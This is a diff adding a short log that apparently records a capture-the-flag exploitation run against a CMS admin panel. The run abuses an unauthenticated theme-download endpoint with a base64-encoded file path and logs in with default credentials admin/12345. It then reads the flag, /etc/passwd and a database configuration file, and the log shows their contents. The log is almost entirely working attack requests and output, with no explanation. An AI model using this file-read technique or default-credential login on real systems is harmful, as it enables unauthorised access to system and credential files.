@@ -1,0 +1,5 @@
+UNAUTH GET /admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc -> 200 loc=None len=243
+LOGIN POST /admin.php?m=user&f=login (admin/12345) -> 301 set-cookie=adminsid=6cbv07t58mjd072suc68loi3u6 loc=http://node4.anna.nssnode.cn:27835/admin.php?m=admin&f=index
+READ /flag -> 200 len=45 cd=attachment; filename="flag.zip" body=b'NSSCTF{c102cd2e-1672-4063-b036-9415a3e09328}\n'
+READ /etc/passwd -> 200 len=1383 cd=attachment; filename="passwd.zip" body=b'root:x:0:0:root:/root:/bin/ash\nbin:x:1:1:bin:/bin:/sbin/nologin\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\nadm:x:3:4:adm:/v'
+READ /var/www/html/system/config/my.php -> 200 len=319 cd=attachment; filename="my.php.zip" body=b"<?php\n$config->installed    = true;\t\n$config->debug        = false;\t\n$config->requestType  = 'PATH_INFO2';\t\n$config->db-"
